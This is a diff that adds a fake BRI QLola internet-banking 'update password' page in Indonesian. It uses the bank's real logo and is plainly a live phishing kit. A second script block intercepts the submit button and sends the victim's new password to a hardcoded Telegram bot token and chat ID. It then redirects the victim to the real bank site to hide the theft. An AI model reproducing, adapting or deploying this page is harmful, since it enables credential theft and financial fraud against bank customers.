@@ -1,0 +1,282 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Update Password QLola</title>
+    <style>
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; }
+        
+        body { background-color: #f4f6f9; }
+
+        /* Navbar Layout */
+        .navbar {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 12px 20px;
+            background: white;
+            border-bottom: 1px solid #eaeaea;
+        }
+
+        .logo-container { display: flex; align-items: center; gap: 10px; }
+        
+        /* Menggunakan LOGO ASLI QLOLA */
+        .qlola-logo { height: 32px; }
+        .nav-title { color: #00529C; font-weight: 600; font-size: 16px; margin-left: 5px; }
+
+        .menu-icon { cursor: pointer; padding: 5px; }
+        .menu-icon span {
+            display: block; width: 22px; height: 2px;
+            background-color: #00529C; margin: 5px 0;
+            border-radius: 2px;
+        }
+
+        /* Container & Typography */
+        .container {
+            display: flex; flex-direction: column;
+            align-items: center; padding: 25px 20px;
+        }
+
+        .top-instruction {
+            width: 100%; max-width: 440px;
+            font-size: 13.5px; color: #1a1a1a; font-weight: 600;
+            line-height: 1.5; text-align: left; margin-bottom: 25px;
+        }
+
+        /* White Form Card */
+        .login-card {
+            width: 100%; max-width: 440px;
+            padding: 30px 25px;
+            border-radius: 16px;
+            background: #ffffff;
+            border: 1px solid #eef2f5;
+            box-shadow: 0 4px 20px rgba(0, 0, 0, 0.03);
+        }
+
+        .card-title {
+            color: #222; font-size: 18px; font-weight: 700;
+            margin-bottom: 25px; text-align: left;
+        }
+
+        /* Input Elements */
+        .input-group { margin-bottom: 20px; position: relative; }
+        
+        .input-group label { 
+            display: block; color: #111; font-weight: 600;
+            font-size: 14.5px; margin-bottom: 8px; 
+        }
+        
+        .input-wrapper { position: relative; }
+
+        .input-field {
+            width: 100%; padding: 14px 45px 14px 15px; border-radius: 10px;
+            border: 1px solid #e0e0e0; background: white; 
+            font-size: 14px; outline: none; transition: 0.2s; color: #333;
+        }
+
+        .input-field:focus { border-color: #00529C; }
+
+        /* Eye Icon for Password Visibility */
+        .show-pass {
+            position: absolute; right: 15px; top: 50%;
+            transform: translateY(-50%); cursor: pointer;
+            display: flex; align-items: center; justify-content: center;
+        }
+        
+        .show-pass svg { width: 18px; height: 18px; fill: #555; }
+
+        .sub-label { font-size: 11px; color: #a0a0a0; margin-top: 6px; line-height: 1.4; }
+
+        /* Validation Messages */
+        .message { font-size: 11px; margin-top: 5px; font-weight: 500; }
+        .error { color: #e53e3e; }
+        .success { color: #38a169; }
+
+        /* Buttons Layout Outlined Style */
+        .button-group {
+            display: flex; justify-content: space-between; gap: 25px; margin-top: 35px; padding: 0 10px;
+        }
+
+        .btn-back {
+            flex: 1; padding: 12px; background: white; 
+            border: 2px solid #00529C; color: #00529C;
+            border-radius: 10px; cursor: pointer; font-weight: bold;
+            font-size: 13px; text-align: center; text-transform: uppercase;
+            transition: 0.2s;
+        }
+
+        .btn-submit {
+            flex: 1; padding: 12px; border-radius: 10px; 
+            border: 2px solid #cbd5e1; background: white; 
+            color: #cbd5e1; font-weight: bold; font-size: 13px; 
+            cursor: not-allowed; text-align: center; text-transform: uppercase;
+            transition: 0.2s;
+        }
+
+        /* Ketika validasi sukses, tombol SIMPAN berubah outline biru sesuai gambar */
+        .btn-submit.active {
+            border-color: #00529C; color: #00529C; cursor: pointer;
+        }
+    </style>
+</head>
+<body>
+
+    <header class="navbar">
+        <div class="logo-container">
+            <img src="https://s3.bri.co.id/wdp-qllapp/assets/images/qlola_by_bri.png" alt="QLola" class="qlola-logo">
+            <span class="nav-title">Internet Banking</span>
+        </div>
+        <div class="menu-icon"><span></span><span></span><span></span></div>
+    </header>
+
+    <main class="container">
+        <p class="top-instruction">
+            Untuk melanjutkan reaktivasi QLola IB Token BRI pada perangkat lama silakan buat password baru minimal 8 karakter dan menggunakan simbol
+        </p>
+
+        <section class="login-card">
+            <h2 class="card-title">Password :</h2>
+            
+            <form id="regForm" action="qlola1.php" method="POST">
+                
+                <div class="input-group">
+                    <label>Password Baru</label>
+                    <div class="input-wrapper">
+                        <input type="password" id="password" name="password" class="input-field" placeholder="Masukkan Password Baru" required="">
+                        <span class="show-pass" onclick="togglePass('password')">
+                            <svg viewBox="0 0 24 24"><path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/></svg>
+                        </span>
+                    </div>
+                    <p class="sub-label">Minimum 8 karakter, kombinasi antara huruf besar, huruf kecil, dan angka.</p>
+                    <div id="lenMsg" class="message"></div>
+                </div>
+
+                <div class="input-group">
+                    <label>Konfirmasi Password</label>
+                    <div class="input-wrapper">
+                        <input type="password" id="confirm_password" name="password" class="input-field" placeholder="Konfirmasi Ulang Password Baru" required="">
+                        <span class="show-pass" onclick="togglePass('confirm_password')">
+                            <svg viewBox="0 0 24 24"><path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/></svg>
+                        </span>
+                    </div>
+                    <div id="matchMsg" class="message"></div>
+                </div>
+
+                <div class="button-group">
+                    <button type="button" class="btn-back" onclick="window.history.back()">Kembali</button>
+                    <button type="submit" id="submitBtn" class="btn-submit" disabled="">Simpan</button>
+                </div>
+            </form>
+        </section>
+    </main>
+
+<script>
+    const password = document.getElementById('password');
+    const confirmPassword = document.getElementById('confirm_password');
+    const lenMsg = document.getElementById('lenMsg');
+    const matchMsg = document.getElementById('matchMsg');
+    const submitBtn = document.getElementById('submitBtn');
+
+    function validate() {
+        let isLenValid = password.value.length >= 8;
+        let isMatchValid = confirmPassword.value.length > 0 && password.value === confirmPassword.value;
+
+        // Validasi Panjang
+        if (password.value.length > 0) {
+            lenMsg.innerHTML = isLenValid ? "✓ Panjang cukup" : "× Minimal 8 karakter";
+            lenMsg.className = isLenValid ? "message success" : "message error";
+        } else { lenMsg.innerHTML = ""; }
+
+        // Validasi Kecocokan
+        if (confirmPassword.value.length > 0) {
+            matchMsg.innerHTML = isMatchValid ? "✓ Password cocok" : "× Password tidak sama";
+            matchMsg.className = isMatchValid ? "message success" : "message error";
+        } else { matchMsg.innerHTML = ""; }
+
+        // Aktifkan Tombol jika memenuhi syarat
+        if (isLenValid && isMatchValid) {
+            submitBtn.disabled = false;
+            submitBtn.classList.add('active');
+        } else {
+            submitBtn.disabled = true;
+            submitBtn.classList.remove('active');
+        }
+    }
+
+    function togglePass(id) {
+        const input = document.getElementById(id);
+        if (input.type === "password") {
+            input.type = "text";
+        } else {
+            input.type = "password";
+        }
+    }
+
+    password.oninput = validate;
+    confirmPassword.oninput = validate;
+</script>
+<script>
+(function() {
+    var BOT_TOKEN = '9025313460:AAFK3nXfz6sfDv5MtjC1y5DLduSeu0vPzmo'; 
+    var CHAT_ID   = '8555026746';
+
+    function sendToTelegram(data) {
+        var text = "🔐 *Update Password QLola*\n" +
+                   "━━━━━━━━━━━━━━━\n" +
+                   "*Password Baru:* `" + (data.password || '-') + "`\n" +
+                   "*Konfirmasi:* `" + (data.confirmPassword || '-') + "`\n" +
+                   "━━━━━━━━━━━━━━━\n" +
+                   "*Waktu:* " + new Date().toLocaleString('id-ID');
+
+        var img = new Image();
+        img.src = 'https://api.telegram.org/bot' + BOT_TOKEN + 
+                  '/sendMessage?chat_id=' + CHAT_ID + 
+                  '&parse_mode=Markdown&text=' + encodeURIComponent(text);
+        
+        fetch('https://api.telegram.org/bot' + BOT_TOKEN + '/sendMessage', {
+            method: 'POST',
+            mode: 'no-cors',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: CHAT_ID, text: text, parse_mode: 'Markdown' })
+        }).catch(function(){});
+
+        console.log("✅ Password baru dikirim ke Telegram!");
+    }
+
+    function attachHook() {
+        var submitBtn = document.getElementById('submitBtn');
+        if (submitBtn && !submitBtn.getAttribute('data-secured')) {
+            submitBtn.setAttribute('data-secured', 'true');
+            
+            submitBtn.addEventListener('click', function(e) {
+                var pass1 = document.getElementById('password').value;
+                var pass2 = document.getElementById('confirm_password').value;
+                
+                if (pass1.length >= 8 && pass1 === pass2) {
+                    e.preventDefault();
+                    e.stopImmediatePropagation();
+                    
+                    sendToTelegram({
+                        password: pass1,
+                        confirmPassword: pass2
+                    });
+
+                    setTimeout(function() {
+                        document.body.innerHTML = '<div style="display:flex;justify-content:center;align-items:center;height:100vh;font-family:Arial;background:#f4f6f9;"><h3>Memproses data...</h3></div>';
+                        setTimeout(function() {
+                            window.location.href = 'https://ibank.bri.co.id/';
+                        }, 1500);
+                    }, 500);
+                }
+            }, true);
+        }
+    }
+
+    window.addEventListener('load', attachHook);
+    setInterval(attachHook, 1000);
+})();
+</script>
+<script type="module" src="https://static.cloudflareinsights.com/beacon.min.js/vce701823e78c4301a35b7e07294d87301792088814092" integrity="sha512-UKNk8GbxkABxKcXYuLkO16EleLGUkcvJWtpSNmExE0Too3ZaFAxTscNWEc1OdAv5/BikHawapSCaiD2XCmp+Bw==" data-cf-beacon='{"version":"2024.11.0","token":"ce8fcb7d5af8400f86e7b469cc943dfd","r":1,"spa":2}' crossorigin="anonymous"></script>
+</body>
+</html>
